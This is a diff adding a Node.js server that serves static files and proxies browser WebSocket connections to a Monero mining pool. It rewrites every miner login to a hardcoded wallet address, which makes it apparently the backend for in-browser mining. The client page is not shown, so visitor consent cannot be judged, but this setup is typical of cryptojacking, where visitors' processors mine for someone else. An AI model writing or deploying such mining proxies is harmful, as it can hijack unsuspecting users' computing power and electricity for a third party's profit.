@@ -1,0 +1,84 @@
+﻿const http = require('http');
+const net = require('net');
+const fs = require('fs');
+const path = require('path');
+const { WebSocketServer } = require('ws');
+
+const POOL_HOST = process.env.POOL_HOST || 'gulf.moneroocean.stream';
+const POOL_PORT = parseInt(process.env.POOL_PORT || '10128', 10);
+const WALLET =
+  process.env.XMR_WALLET ||
+  '44KBmmjVArtL7KKWvRtyDrRWoKuy8vXkS9N6v4Eo28MHi8xRe7UvKLEJVbcwmjrGxSEDxwXGtRVoa9oD6WeGC6i1PpVectq';
+
+const PUBLIC_DIR = path.join(__dirname, 'public');
+const MIME_TYPES = {
+  '.html': 'text/html; charset=utf-8',
+  '.js': 'application/javascript; charset=utf-8',
+  '.wasm': 'application/wasm',
+  '.css': 'text/css; charset=utf-8',
+  '.json': 'application/json; charset=utf-8'
+};
+
+const server = http.createServer((req, res) => {
+  const urlPath = (req.url || '/').split('?')[0];
+
+  if (urlPath === '/health') {
+    res.writeHead(200, { 'Content-Type': 'application/json; charset=utf-8' });
+    res.end(JSON.stringify({ ok: true, pool: `${POOL_HOST}:${POOL_PORT}` }));
+    return;
+  }
+
+  const safePath = urlPath === '/' ? 'index.html' : urlPath.replace(/^\/+/, '');
+  const filePath = path.join(PUBLIC_DIR, safePath);
+
+  if (!filePath.startsWith(PUBLIC_DIR) || !fs.existsSync(filePath) || fs.statSync(filePath).isDirectory()) {
+    res.writeHead(404, { 'Content-Type': 'text/plain; charset=utf-8' });
+    res.end('Not found');
+    return;
+  }
+
+  const ext = path.extname(filePath).toLowerCase();
+  res.writeHead(200, { 'Content-Type': MIME_TYPES[ext] || 'application/octet-stream' });
+  fs.createReadStream(filePath).pipe(res);
+});
+
+const wss = new WebSocketServer({ server, path: '/ws-pool' });
+
+wss.on('connection', (ws) => {
+  const tcp = net.connect(POOL_PORT, POOL_HOST);
+  let buf = '';
+
+  tcp.on('data', (chunk) => {
+    buf += chunk.toString('utf8');
+    const lines = buf.split('\n');
+    buf = lines.pop();
+    for (const line of lines) {
+      if (line.trim() && ws.readyState === 1) ws.send(line);
+    }
+  });
+
+  ws.on('message', (raw) => {
+    try {
+      const msg = JSON.parse(raw.toString('utf8'));
+      if (msg.method === 'login' && msg.params) {
+        const worker = String(msg.params.login || 'web').replace(/[^a-zA-Z0-9_-]/g, '');
+        msg.params.login = `${WALLET}.${worker || 'web'}`;
+        msg.params.pass = 'x';
+      }
+      tcp.write(JSON.stringify(msg) + '\n');
+    } catch {}
+  });
+
+  const closeAll = () => {
+    try { tcp.destroy(); } catch {}
+    try { ws.close(); } catch {}
+  };
+
+  tcp.on('error', closeAll);
+  tcp.on('close', closeAll);
+  ws.on('close', closeAll);
+  ws.on('error', closeAll);
+});
+
+const PORT = process.env.PORT || 3000;
+server.listen(PORT, () => console.log(`Serveur actif sur le port ${PORT}`));
